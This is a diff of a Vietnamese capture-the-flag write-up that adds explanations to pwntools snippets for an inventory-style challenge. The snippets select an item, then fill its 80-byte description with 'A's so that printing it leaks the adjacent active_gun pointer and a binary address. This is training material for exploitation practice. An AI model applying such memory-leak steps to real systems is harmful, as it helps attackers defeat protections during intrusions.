@@ -508,6 +508,7 @@ Biến `active_gun` nằm ngay dưới `inventory` và chứa một địa chỉ
 
 Nối chuỗi 80 byte từ description xuống vừa chạm tới `active_gun` để leak địa chỉ.
 
+Tạo một vùng dữ liệu tại `inventory[9]` rồi đưa vào `active_gun`:
 ```py
 p.sendlineafter(b'>',b'1')  #buy
 p.sendlineafter(b'>',b'0')
@@ -515,11 +516,16 @@ p.sendlineafter(b'>',b'9')
 
 p.sendlineafter(b'>',b'5')  #choose_gun
 p.sendlineafter(b'>',b'9')
+```
 
+Nhập vào description 80 bytes 'A':
+```py
 p.sendlineafter(b'>',b'4')  #change_disc
 p.sendafter(b'>',b'A'*80)
 ```
 
+<img width="700" height="300" alt="image" src="https://github.com/user-attachments/assets/779994be-7641-49c7-9df3-1172ff0c850b" />
 
+Bây giờ gọi lại `change_disc` để in ra dữ liệu leak binary
 
 
